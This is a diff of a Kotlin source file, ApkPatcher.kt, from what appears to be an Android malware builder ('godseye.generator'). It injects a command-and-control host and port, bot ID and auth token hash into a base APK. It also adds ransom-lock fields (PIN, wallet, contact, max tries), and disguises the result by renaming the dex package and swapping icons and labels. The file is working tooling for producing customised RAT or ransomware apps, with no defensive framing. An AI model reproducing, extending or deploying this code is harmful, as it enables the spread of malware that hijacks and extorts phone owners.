@@ -1,71 +1,62 @@
+// language: Kotlin, file: ApkPatcher.kt, target: Android (generator)
 package com.godseye.generator
 
+import org.json.JSONObject
+import java.io.ByteArrayOutputStream
 import java.io.File
-import java.io.FileOutputStream
+import java.io.FilterOutputStream
+import java.io.OutputStream
 import java.util.zip.CRC32
 import java.util.zip.ZipEntry
 import java.util.zip.ZipInputStream
 import java.util.zip.ZipOutputStream
 
-data class PatchSpec(
-    val c2Host: String, val c2Port: Int, val botId: String,
-    val genId: String, val tokenHash: String, val appLabel: String,
-    val pkgName: String, val scheme: String, val iconSet: Map<String, ByteArray>,
-    val versionName: String = "1.0",
-    val versionCode: Int    = 1,
-    val lockPin: String  = "",
-    val wallet: String   = "",
-    val contact: String  = "",
-    val maxTries: Int    = 5
-)
-
 object ApkPatcher {
 
-    fun patch(baseApk: ByteArray, spec: PatchSpec, workDir: File): ByteArray {
-        val cfg = buildString {
-            append("{\"c2_host\":\"${spec.c2Host}\"")
-            append(",\"c2_port\":${spec.c2Port}")
-            append(",\"bot_id\":\"${spec.botId}\"")
-            append(",\"gen_id\":\"${spec.genId}\"")
-            append(",\"token_hash\":\"${spec.tokenHash}\"")
-            append(",\"scheme\":\"${spec.scheme}\"")
-            append(",\"path\":\"/ws\"")
-            if (spec.lockPin.isNotBlank()) {
-                append(",\"lock_pin\":\"${spec.lockPin}\"")
-                append(",\"wallet\":\"${spec.wallet}\"")
-                append(",\"contact\":\"${spec.contact}\"")
-                append(",\"max_tries\":${spec.maxTries}")
-            }
-            append("}")
-        }.toByteArray(Charsets.UTF_8)
-
-        val out = File(workDir, "patched.apk").apply { delete() }
+    fun patch(baseApk: ByteArray, spec: PatchSpec, cacheDir: File): ByteArray {
+        val cfgBytes = buildConfigJson(spec).toByteArray(Charsets.UTF_8)
+        val outBuf = ByteArrayOutputStream(baseApk.size + 2048)
+        val counting = CountingOutputStream(outBuf)
 
         ZipInputStream(baseApk.inputStream()).use { zin ->
-            ZipOutputStream(FileOutputStream(out)).use { zout ->
+            ZipOutputStream(counting).use { zout ->
                 var e = zin.nextEntry
                 while (e != null) {
                     val name = e.name
                     var data = zin.readBytes()
 
-                    if (name == "assets/config.json") data = cfg
+                    when {
+                        name == "assets/config.json" -> data = cfgBytes
 
-                    if (name == "AndroidManifest.xml") data = ManifestPatch.patch(data, spec)
+                        name == "AndroidManifest.xml" ->
+                            data = ManifestPatch.patch(data, spec)
 
-                    if (name.endsWith(".png") && spec.iconSet.isNotEmpty()) {
-                        val bucket = spec.iconSet.keys.firstOrNull { name.startsWith(it) }
-                        if (bucket != null) data = spec.iconSet[bucket]!!
+                        name.startsWith("classes") && name.endsWith(".dex") &&
+                                spec.pkgName.isNotBlank() ->
+                            data = DexRename.rename(data, spec.pkgName)
+
+                        name.endsWith(".png") && spec.iconSet.isNotEmpty() -> {
+                            val bucket = spec.iconSet.keys.firstOrNull { name.startsWith(it) }
+                            if (bucket != null) data = spec.iconSet[bucket]!!
+                        }
                     }
 
                     val entry = ZipEntry(name)
+                    entry.time = e.time
                     if (e.method == ZipEntry.STORED) {
                         entry.method = ZipEntry.STORED
                         entry.size = data.size.toLong()
                         entry.compressedSize = data.size.toLong()
                         entry.crc = crc32(data)
+                        val align = if (name.endsWith(".so")) 4096 else 4
+                        val nameBytes = name.toByteArray(Charsets.UTF_8).size
+                        val headerBase = counting.count + 30L + nameBytes
+                        val pad = ((align - (headerBase % align)) % align).toInt()
+                        if (pad > 0) entry.extra = ByteArray(pad)
                     } else {
                         entry.method = ZipEntry.DEFLATED
                     }
+
                     zout.putNextEntry(entry)
                     zout.write(data)
                     zout.closeEntry()
@@ -74,10 +65,43 @@ object ApkPatcher {
                 }
             }
         }
-        return out.readBytes()
+        return outBuf.toByteArray()
     }
 
-    private fun crc32(b: ByteArray): Long {
-        val c = CRC32(); c.update(b); return c.value
+    private fun buildConfigJson(spec: PatchSpec): String {
+        return JSONObject()
+            .put("c2_host", spec.c2Host)
+            .put("c2_port", spec.c2Port)
+            .put("scheme", spec.scheme)
+            .put("bot_id", spec.botId)
+            .put("gen_id", spec.genId)
+            .put("token_hash", spec.tokenHash)
+            .put("lock_pin", spec.lockPin)
+            .put("wallet", spec.wallet)
+            .put("contact", spec.contact)
+            .put("max_tries", spec.maxTries)
+            .put("version_name", spec.versionName)
+            .toString()
+    }
+
+    private fun crc32(data: ByteArray): Long {
+        val c = CRC32()
+        c.update(data)
+        return c.value
+    }
+
+    private class CountingOutputStream(out: OutputStream) : FilterOutputStream(out) {
+        var count: Long = 0L
+            private set
+
+        override fun write(b: Int) {
+            out.write(b)
+            count++
+        }
+
+        override fun write(b: ByteArray, off: Int, len: Int) {
+            out.write(b, off, len)
+            count += len
+        }
     }
 }
